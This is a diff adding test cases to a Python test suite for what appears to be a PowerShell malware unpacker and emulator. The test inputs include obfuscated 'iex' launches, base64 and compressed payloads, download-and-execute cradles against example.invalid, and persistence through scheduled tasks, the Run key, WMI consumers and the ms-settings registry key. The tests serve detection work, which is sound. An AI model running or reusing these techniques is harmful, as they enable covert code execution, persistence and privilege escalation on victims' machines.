@@ -11,7 +11,8 @@ import unpack_powershell
 from tests.test_batch import followed, started
 from tests.test_cli import pe_fixture
 from unpack_script import World, command_contexts, script_contexts
-from unpack_start import started_as
+from unpack_start import Start, started_as
+from unpack_win32io import Win32IO
 
 CWD = r"C:\Temp"
 PATH = CWD + r"\demo.ps1"
@@ -57,6 +58,18 @@ class PowerShellTests(unittest.TestCase):
             ("$c = Get-Command '*-Expression'; & $c ([string]::Format('{0} {1}', 'start-process', 'demo.exe'))", True),
             ("sal demo Invoke-Expression; demo ((('start-process#demo.exe' -split '#') -join ' ') -replace 'DEMO','demo')", False),
             ("& ($PSHome[4]+$PSHome[30]+'x') 'start-process demo.exe'", False),
+            ("$s='exe.omed ssecorp-trats'; iex (-join $s[$s.Length..0])", False),
+            ("iex ('stXrt-process demo.eQe' -creplace 'X','a' -ireplace 'q','x')", False),
+            ("'start-process demo.exe' | & ('ie'+'x')", False),
+            ("& 'saps' demo.exe", False),
+            (". ('sta'+'rt') demo.exe", False),
+            ("$x='iex'; .$x 'start-process demo.exe'", False),
+            ("Set-Variable -Name p -Value 'demo.exe'; start (Get-Variable p -ValueOnly)", False),
+            ("nv p 'demo.exe'; start (gv p).Value", False),
+            ("iex ('start-process ' +\n 'demo.exe')", False),
+            ("Microsoft.PowerShell.Management\\Start-Process demo.exe", False),
+            ("$e=New-Object System.Text.UTF8Encoding; iex $e.GetString([Convert]::FromBase64String('" +
+             base64.b64encode(START.encode()).decode() + "'))", False),
         )
         for source, doubtful in cases:
             with self.subTest(source=source):
@@ -106,6 +119,9 @@ class PowerShellTests(unittest.TestCase):
                       f"$zip=[IO.Compression.{kind}]::new($ms,[IO.Compression.CompressionMode]::Decompress); ")
             with self.subTest(kind=kind):
                 self.assert_launch(prefix + "$r=[IO.StreamReader]::new($zip); iex ($r.ReadToEnd())")
+                self.assert_launch(f"iex (New-Object IO.StreamReader(New-Object IO.Compression.{kind}([IO.MemoryStream]"
+                                   f"[Convert]::FromBase64String('{base64.b64encode(compressed).decode()}'),"
+                                   "[IO.Compression.CompressionMode]::Decompress))).ReadToEnd()")
                 self.assert_launch(prefix + "$o=[IO.MemoryStream]::new(); $zip.CopyTo($o); "
                                    "iex ([Text.Encoding]::UTF8.GetString($o.ToArray()))")
 
@@ -159,6 +175,14 @@ class PowerShellTests(unittest.TestCase):
             "$w = .('new-object') -ComObject WScript.Shell; $w.Run('demo.exe')",
             "$w = [wmiClass]'Win32_Process'; $w.Create('demo.exe')",
             "$a = @{ FilePath='demo.exe'; ArgumentList='/q' }; Start-Process @a",
+            "function Go { [CmdletBinding()] param([Parameter(Mandatory=$true)][string]$p, [switch]$h, $q='demo.exe') "
+            "if ($p -eq 'x') { start $q } }; Go -h -p x",
+            "$c = [ordered]@{ p='demo.exe' }; start $c.p",
+            "$c = [pscustomobject]@{ p='demo.exe' }; start $c.p",
+            "Invoke-Command -ScriptBlock { param($p) start $p } -ArgumentList 'demo.exe'",
+            "Start-Job -ScriptBlock { param($p) start $p } -ArgumentList 'demo.exe'",
+            "icm ([scriptblock]::Create('start-process demo.exe'))",
+            "$d = Split-Path -Parent $PSCommandPath; start \"$d\\demo.exe\"",
         ):
             with self.subTest(source=source):
                 self.assert_launch(source, " /q" if "@a" in source else "")
@@ -184,6 +208,29 @@ class PowerShellTests(unittest.TestCase):
                 _, world, _ = self.read(request)
                 self.assertIsNone(world.state(TARGET))
                 self.assertEqual(world.observations, [("download-url", "https://example.invalid/demo", False)])
+
+    def test_requests_inside_expressions(self):
+        url = "https://example.invalid/a"
+        for source in (
+            f"iex (New-Object Net.WebClient).DownloadString('{url}')",
+            f"$c=New-Object Net.WebClient; iex $c.DownloadString('{url}')",
+            f"iex (iwr {url} -UseBasicParsing).Content",
+            f"iex (irm '{url}')",
+            f"$w=New-Object Net.WebClient; $w.DownloadFileAsync([uri]'{url}', 'a.exe')",
+            f"$x=New-Object -ComObject MSXML2.XMLHTTP; $x.open('GET','{url}',$false)",
+            f"$r=[Net.WebRequest]::Create('{url}')",
+            f"$b=$h.GetByteArrayAsync('{url}').Result",
+            f"wget {url} -OutFile a.exe",
+            f"curl {url} | iex",
+        ):
+            with self.subTest(source=source):
+                _, world, _ = self.read(source)
+                self.assertIn(("download-url", url, False), world.observations)
+        _, world, _ = self.read(f"curl -o a.exe {url}; Write-Host '(irm {url}/b)'")
+        self.assertNotIn(("download-url", url + "/b", False), world.observations)
+        self.assertIn("windows-tool", [kind for kind, _, _ in world.observations])
+        _, world, _ = self.read("Set-WmiInstance -Class CommandLineEventConsumer -Arguments @{Name='x'}")
+        self.assertEqual([kind for kind, _, _ in world.observations], ["windows-tool"])
 
     def test_start_redirects_and_scope(self):
         steps, world, _ = self.read("Start-Process demo.exe -NoNewWindow -Wait -RSO log.txt -RSE error.txt")
@@ -277,6 +324,18 @@ class FollowedPowerShellTests(unittest.TestCase):
             ('Set-Content "$([Environment]::GetFolderPath(\'Startup\'))\\u.bat" "C:\\Work\\a.exe b"',
              {("scheduled", r'"C:\Work\a.exe" b', False)}, None),
         )
+        scheduled = {("scheduled", r'"C:\Work\a.exe" z', False)}
+        cases += (
+            (r"$a=New-ScheduledTaskAction 'C:\Work\a.exe' z; Register-ScheduledTask Up -Action $a", scheduled, None),
+            (r"$a=@(New-ScheduledTaskAction -Execute C:\Work\a.exe -Argument z); Register-ScheduledTask Up -Action $a",
+             scheduled, None),
+            (r"$p=@{TaskName='Up'; Action=(New-ScheduledTaskAction -Execute C:\Work\a.exe -Argument z)}; "
+             "Register-ScheduledTask @p", scheduled, None),
+            (r"[Microsoft.Win32.Registry]::SetValue('HKEY_CURRENT_USER\Software\Microsoft\Windows\CurrentVersion\Run',"
+             r"'Up','C:\Work\a.exe z')", scheduled, None),
+            (r"foreach($f in Get-ChildItem C:\Work -Filter a*.exe){ & $f.FullName z }", started(r'"C:\Work\a.exe" z'), None),
+            (r"if (Test-Path -Path C:\Work\a.exe -PathType Leaf) { saps C:\Work\a.exe z }", started(r'"C:\Work\a.exe" z'), None),
+        )
         cases += (((read + "for($i=0;$i -lt $d.Length;$i++){$d[$i]=$d[$i] -bxor 65}\n"
                     "Set-Content C:\\Work\\w.exe -Value $d -Encoding Byte; saps C:\\Work\\w.exe").replace(
                         coded, base64.b64encode(bytes(value ^ 65 for value in program * 64)).decode()), own, program * 64),)
@@ -286,6 +345,15 @@ class FollowedPowerShellTests(unittest.TestCase):
                 self.assertLessEqual(expected, launches)
                 if written is not None:
                     self.assertEqual(disk[r"c:\work\w.exe"], written)
+
+    def test_the_default_value_of_a_registry_key_is_recorded(self):
+        key = r"HKCU:\Software\Classes\ms-settings\Shell\Open\command"
+        for command in (f"New-Item -Path {key} -Value a.exe -Force", f"Set-Item {key} a.exe"):
+            with self.subTest(command=command):
+                io = Win32IO(None, 8, Start.first(b"parent", "parent.exe"), 0x140000000, {})
+                io.note_started(f'powershell -c "{command}"')
+                self.assertEqual(list(io.potential_starts),
+                                 [(r"hkcu\software\classes\ms-settings\shell\open\command", "")])
 
     def test_what_cannot_be_told_is_not_written_as_text(self):
         _, _, disk = followed(r"powershell -File C:\Work\go.ps1", {"go.ps1": "sc C:\\Work\\w.txt $t.Substring($t.Length)"})
